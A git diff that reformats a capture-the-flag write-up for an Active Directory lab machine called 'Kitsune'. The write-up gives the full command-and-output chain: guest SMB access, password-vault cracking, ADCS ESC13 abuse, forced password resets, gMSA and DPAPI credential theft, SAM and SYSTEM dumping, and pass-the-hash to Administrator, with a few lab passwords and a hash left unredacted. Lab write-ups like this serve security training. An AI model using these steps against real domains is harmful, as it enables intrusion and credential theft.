@@ -1,6 +1,8 @@
-# Enumeration
+# Kitsune
 
-## Nmap
+## Enumeration
+
+### Nmap
 
 ```
 nmap 10.1.153.9 -sCV -p- 
@@ -287,7 +289,7 @@ Host script results:
 
 ```
 
-- we generate hosts file from `nxc` and add it to `/etc/hosts`
+* we generate hosts file from `nxc` and add it to `/etc/hosts`
 
 ```
 └─# nxc smb 10.1.153.9 -u 'Guest' -p '' --generate-hosts-file hosts.txt
@@ -298,7 +300,7 @@ SMB         10.1.153.9      445    DC01             [+] kitsune.local\Guest:
 10.1.153.9     DC01.kitsune.local kitsune.local DC01
 ```
 
-## SMB
+### SMB
 
 ```
 smbmap -u guest -p '' -H 10.1.153.9 -r
@@ -375,8 +377,8 @@ SMBMap - Samba Share Enumerator v1.10.7 | Shawn Evans - ShawnDEvans@gmail.com
 [*] Closed 1 connections
 ```
 
-- since we don’t have any creds we use `guest creds` and try to authenticate with smb and list shares
-- we could see that we have file called `logins.psafe3`  and download it
+* since we don’t have any creds we use `guest creds` and try to authenticate with smb and list shares
+* we could see that we have file called `logins.psafe3` and download it
 
 ```
 smbmap -u guest -p '' -H 10.1.153.9 --download ./Files/logins.psafe3
@@ -404,13 +406,13 @@ SMBMap - Samba Share Enumerator v1.10.7 | Shawn Evans - ShawnDEvans@gmail.com
 
 ```
 
-### Cracking
+#### Cracking
 
 ```
  pwsafe2john 10.1.153.9-Files_logins.psafe3 > hash_psafe3.txt
 ```
 
-- we use `pwsafe2john` for a crackable hash for john
+* we use `pwsafe2john` for a crackable hash for john
 
 ```
 john hash_psafe3.txt --wordlist=/usr/share/wordlists/rockyou.txt
@@ -429,15 +431,15 @@ Use the "--show" option to display all of the cracked passwords reliably
 Session completed
 ```
 
-![pwsafe login](Kitsune/image.png)
+![pwsafe login](<../.gitbook/assets/image (8).png>)
 
-- we find 3 creds
+* we find 3 creds
 
-![pwsafe creds](Kitsune/image%201.png)
+![pwsafe creds](<../.gitbook/assets/image 1 (7).png>)
 
-# Access as ranch
+## Access as ranch
 
-- we test whether these creds work or not using `nxc`
+* we test whether these creds work or not using `nxc`
 
 ```
 nxc smb 10.1.153.9 -u ranch -p '<REDACTED>' --shares
@@ -458,7 +460,7 @@ SMB         10.1.153.9      445    DC01             NETLOGON        READ        
 SMB         10.1.153.9      445    DC01             SYSVOL          READ            Logon server share
 ```
 
-## Bloodhound
+### Bloodhound
 
 ```
 bloodhound-python -d kitsune.local -u ranch -p '<REDACTED>' -ns 10.1.153.9 -c all
@@ -487,14 +489,14 @@ INFO: Querying computer: DC01.kitsune.local
 INFO: Done in 01M 08S
 ```
 
-![Domain Users of kitsune.local](Kitsune/image%202.png)
+![Domain Users of kitsune.local](<../.gitbook/assets/image 2 (7).png>)
 
-- we mark the user `ranch` as owned
-- but we couldn’t find any interesting relationships from `ranch`
+* we mark the user `ranch` as owned
+* but we couldn’t find any interesting relationships from `ranch`
 
-# Access as schlop
+## Access as schlop
 
-## certipy-ad
+### certipy-ad
 
 ```
 certipy-ad find -u ranch -p '<REDACTED>' -dc-ip 10.1.153.9 -vulnerable -stdout
@@ -599,9 +601,9 @@ Certificate Templates
       ESC13                             : Template allows client authentication and issuance policy is linked to group 'CN=HelpDesk,CN=Users,DC=kitsune,DC=local'.
 ```
 
-- we find `esc13` vuln in adcs
+* we find `esc13` vuln in adcs
 
-### Exploitation
+#### Exploitation
 
 ```
 certipy-ad req -u ranch -p 'R@nch2026!' -dc-ip 10.1.153.9 -template Kitsune-User -ca kitsune-DC01-CA -target dc01.kitsune.local
@@ -620,7 +622,7 @@ Would you like to save the private key? (y/N): Y
 [-] Failed to request certificate
 ```
 
-- I have asked chatgpt about this error it said to add this parameter `-key-size 4096` the explaination was the the public key size is small
+* I have asked chatgpt about this error it said to add this parameter `-key-size 4096` the explaination was the the public key size is small
 
 ```
 certipy-ad req -u ranch -p 'R@nch2026!' -dc-ip 10.1.153.9 -template Kitsune-User -ca kitsune-DC01-CA -target DC01.kitsune.local -key-size 4096
@@ -639,7 +641,7 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 [*] Wrote certificate and private key to 'ranch.pfx'
 ```
 
-- we authenticate to get the `.ccache` with the perms over the group `helpdesk`
+* we authenticate to get the `.ccache` with the perms over the group `helpdesk`
 
 ```
 certipy-ad auth -pfx ranch.pfx -dc-ip 10.1.153.9
@@ -662,25 +664,25 @@ Certipy v5.1.0 - by Oliver Lyak (ly4k)
 
 ```
 
-- we export it to our `KRB5CCNAME`
+* we export it to our `KRB5CCNAME`
 
 ```
 └─# export KRB5CCNAME=ranch.ccache
 ```
 
-![HelpDesk group has generic all perms over schlop](Kitsune/image%203.png)
+![HelpDesk group has generic all perms over schlop](<../.gitbook/assets/image 3 (6).png>)
 
-- we change the password of the user `schlop` with our user `ranch` which has perms from `helpdesk` group
-- we use kerberos authentication to perform this action
+* we change the password of the user `schlop` with our user `ranch` which has perms from `helpdesk` group
+* we use kerberos authentication to perform this action
 
 ```
 └─# bloodyad --host DC01.kitsune.local -d kitsune.local -u ranch -k set password schlop password
 [+] Password changed successfully!
 ```
 
-### user.txt
+#### user.txt
 
-- we login using `evil-winrm` as the user `schlop` with our password we set `password`
+* we login using `evil-winrm` as the user `schlop` with our password we set `password`
 
 ```
 └─# evil-winrm -i dc01.kitsune.local -u schlop -p password
@@ -707,9 +709,9 @@ Info: Connection successful
 HSM{<REDACTED>}
 ```
 
-# Access as pebble
+## Access as pebble
 
-- we find a `.cred` file on the `documents` folder
+* we find a `.cred` file on the `documents` folder
 
 ```
 *Evil-WinRM* PS C:\Users\schlop\Desktop> cd ../Documents
@@ -737,7 +739,7 @@ Mode                 LastWriteTime         Length Name
 </Objs>
 ```
 
-- since its `dpapi` encrypted with user `schlop` we decrypt it
+* since its `dpapi` encrypted with user `schlop` we decrypt it
 
 ```
 *Evil-WinRM* PS C:\Users\schlop\Documents> $pass = import-clixml -path "C:/Users/schlop/Documents/networkAuth.cred"
@@ -745,12 +747,12 @@ Mode                 LastWriteTime         Length Name
 <REDACTED>
 ```
 
-# Access as svc_gmsa$
+## Access as svc\_gmsa$
 
-![pebble member of IT group has ReadGSMSPassword perms over the user svc_gmsa$](Kitsune/image%204.png)
+![pebble member of IT group has ReadGSMSPassword perms over the user svc\_gmsa$](<../.gitbook/assets/image 4 (6).png>)
 
-- The user `pebble` is member of `IT` group which has `ReadGMSAPassword` perms on the user `svc_gmsa$`
-- we use `nxc` to get the ntlm hash of the user `svc_gmsa$`
+* The user `pebble` is member of `IT` group which has `ReadGMSAPassword` perms on the user `svc_gmsa$`
+* we use `nxc` to get the ntlm hash of the user `svc_gmsa$`
 
 ```
 └─# nxc ldap DC01.kitsune.local -u pebble -p 'PebbleIs47!' --gmsa
@@ -760,9 +762,9 @@ LDAP        10.1.153.9      389    DC01             [*] Getting GMSA Passwords
 LDAP        10.1.153.9      389    DC01             Account: svc_gmsa$            NTLM: <REDACTED>     PrincipalsAllowedToReadPassword: IT
 ```
 
-![svc_gmsa$ is a member of Backup Operators](Kitsune/image%205.png)
+![svc\_gmsa$ is a member of Backup Operators](<../.gitbook/assets/image 5 (6).png>)
 
-- we use nxc module `backup_operator` to get `sam` of the system
+* we use nxc module `backup_operator` to get `sam` of the system
 
 ```
 nxc smb 10.1.153.9 -u 'svc_gmsa$' -H 'b8696283f6628ac0ccee1434a519ba06' -M backup_operator
@@ -787,13 +789,13 @@ BACKUP_O... 10.1.153.9      445    DC01             [*] Use the domain admin acc
 BACKUP_O... 10.1.153.9      445    DC01             [*] netexec smb dc_ip -u user -p pass -x "del C:\Windows\sysvol\sysvol\SECURITY && del C:\Windows\sysvol\sysvol\SAM && del C:\Windows\sysvol\sysvol\SYSTEM" 
 ```
 
-- i was not able to fix the error by
+* i was not able to fix the error by
 
 ```
 netexec smb dc_ip -u user -p pass -x "del C:\Windows\sysvol\sysvol\SECURITY && del C:\Windows\sysvol\sysvol\SAM && del C:\Windows\sysvol\sysvol\SYSTEM" 
 ```
 
-- so i have downloaded it manually
+* so i have downloaded it manually
 
 ```
 smbclient //10.1.153.9/SYSVOL -U 'kitsune.local/svc_gmsa$' --pw-nt-hash
@@ -821,9 +823,9 @@ getting file \SYSTEM of size 19251200 as SYSTEM (2490.1 KiloBytes/sec) (average 
 smb: \> exit
 ```
 
-# Shell as Administrator
+## Shell as Administrator
 
-- Using the `sam` and `system` we run `secretsdump`
+* Using the `sam` and `system` we run `secretsdump`
 
 ```
 impacket-secretsdump -sam SAM -system SYSTEM local
@@ -841,7 +843,7 @@ DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c0
 [*] Cleaning up...
 ```
 
-## root.txt
+### root.txt
 
 ```
 evil-winrm -i 10.1.153.9 -u Administrator -H '<REDACTED>'
@@ -887,10 +889,10 @@ Info: Connection successful
 HSM{<REDACTED>}
 ```
 
-# Secretsdump for fun
+## Secretsdump for fun
 
 ```
 impacket-secretsdump kitsne.local/Administrator@10.1.153.9 -hashes <REDACTED>
 ```
 
-![secretsdump](Kitsune/image%206.png)
+![secretsdump](<../.gitbook/assets/image 6 (4).png>)
